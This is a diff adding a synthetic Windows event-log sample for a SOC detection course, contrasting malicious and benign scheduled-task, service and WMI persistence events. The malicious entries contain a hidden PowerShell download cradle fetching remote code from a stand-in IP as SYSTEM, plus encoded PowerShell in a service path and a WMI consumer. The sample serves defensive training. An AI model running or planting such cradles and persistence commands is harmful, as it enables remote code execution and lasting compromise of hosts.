@@ -1,0 +1,76 @@
+# SYNTHETIC Windows Security/System/TaskScheduler event sample — SOC-200 Module 06. NOT a real capture.
+# Host WS01 (CORP\jsmith). Times UTC. Scenario date 2026-12-16. Mirrors the Sysmon sample:
+# the same persistence burst, seen through the NATIVE Windows channels you rely on when Sysmon
+# is absent. Audit Other Object Access (4698-4702) and Audit Security System Extension (4697)
+# are ON in this environment. 7045 is in the System log by default.
+
+# ============================================================================
+# SCHEDULED TASKS  (Security 4698 + Microsoft-Windows-TaskScheduler/Operational 106)
+# ============================================================================
+
+# MALICIOUS: task runs a download cradle every 15 min as SYSTEM. Read the <Command>/<Arguments>.
+EID=4698  UTC=2026-12-16T10:05:14Z  Channel=Security  Host=WS01  "A scheduled task was created"
+  TaskName=\MicrosoftEdgeUpdateTaskMachineCore
+  SubjectUserName=jsmith  SubjectDomainName=CORP
+  TaskContent(XML excerpt):
+    <Principals><Principal><UserId>S-1-5-18</UserId><RunLevel>HighestAvailable</RunLevel></Principal></Principals>
+    <Triggers><TimeTrigger><Repetition><Interval>PT15M</Interval></Repetition></TimeTrigger></Triggers>
+    <Actions><Exec>
+      <Command>powershell.exe</Command>
+      <Arguments>-nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('http://203.0.113.37/u')</Arguments>
+    </Exec></Actions>
+
+EID=106  UTC=2026-12-16T10:05:14Z  Channel=Microsoft-Windows-TaskScheduler/Operational  Host=WS01  "Task registered"
+  TaskName=\MicrosoftEdgeUpdateTaskMachineCore  UserContext=CORP\jsmith
+
+# BENIGN: GoogleUpdate task from the signed Chrome installer (contrast — do not alert).
+EID=4698  UTC=2026-12-16T08:30:55Z  Channel=Security  Host=WS01  "A scheduled task was created"
+  TaskName=\GoogleUpdateTaskMachineUA
+  SubjectUserName=jsmith  SubjectDomainName=CORP
+  TaskContent(XML excerpt):
+    <Actions><Exec>
+      <Command>C:\Program Files (x86)\Google\Update\GoogleUpdate.exe</Command>
+      <Arguments>/ua /installsource scheduler</Arguments>
+    </Exec></Actions>
+
+EID=106  UTC=2026-12-16T08:30:55Z  Channel=Microsoft-Windows-TaskScheduler/Operational  Host=WS01  "Task registered"
+  TaskName=\GoogleUpdateTaskMachineUA  UserContext=CORP\jsmith
+
+# Lifecycle: the attacker later UPDATES the malicious task's action (4702 / TaskScheduler 140).
+EID=4702  UTC=2026-12-16T11:40:21Z  Channel=Security  Host=WS01  "A scheduled task was updated"
+  TaskName=\MicrosoftEdgeUpdateTaskMachineCore  SubjectUserName=jsmith
+
+# ============================================================================
+# SERVICES  (System 7045 + Security 4697)
+# ============================================================================
+
+# MALICIOUS: brand-new service whose ImagePath is a cmd one-liner -> SYSTEM at boot.
+EID=7045  UTC=2026-12-16T10:11:02Z  Channel=System  Host=WS01  "A new service was installed"
+  ServiceName=WindowsTelemetrySvc
+  ImagePath="%COMSPEC% /c powershell -nop -w hidden -enc SQBFAFgAIAB..."
+  ServiceType=user mode service  StartType=auto start  ServiceAccount=LocalSystem
+
+EID=4697  UTC=2026-12-16T10:11:02Z  Channel=Security  Host=WS01  "A service was installed in the system"
+  ServiceName=WindowsTelemetrySvc
+  ServiceFileName="%COMSPEC% /c powershell -nop -w hidden -enc SQBFAFgAIAB..."
+  ServiceType=0x10  ServiceStartType=2  ServiceAccount=LocalSystem
+  SubjectUserName=jsmith
+
+# BENIGN: Defender platform service install from the signed MMP installer (contrast).
+EID=7045  UTC=2026-12-16T08:45:10Z  Channel=System  Host=WS01  "A new service was installed"
+  ServiceName=WinDefend
+  ImagePath="C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.24090.11-0\MsMpEng.exe"
+  ServiceType=win32 share process  StartType=auto start  ServiceAccount=LocalSystem
+
+# NOTE: the Spooler ImagePath REWRITE (service hijack) does NOT raise 7045/4697 — it is a
+# modification of an existing service, visible only as the Sysmon EID 13 in the other sample.
+# That gap is the lesson: 7045/4697 catch NEW services; hijacks need registry telemetry.
+
+# ============================================================================
+# WMI  (Microsoft-Windows-WMI-Activity/Operational 5861 — back-stop for Sysmon 19/20/21)
+# ============================================================================
+
+EID=5861  UTC=2026-12-16T10:08:07Z  Channel=Microsoft-Windows-WMI-Activity/Operational  Host=WS01
+  "Permanent event subscription created"
+  ESS=root\subscription  Consumer="CommandLineEventConsumer=\"SysPerfConsumer\""
+  PossibleCause="...CommandLineTemplate=powershell.exe -nop -w hidden -enc SQBFAFgAIAB..."
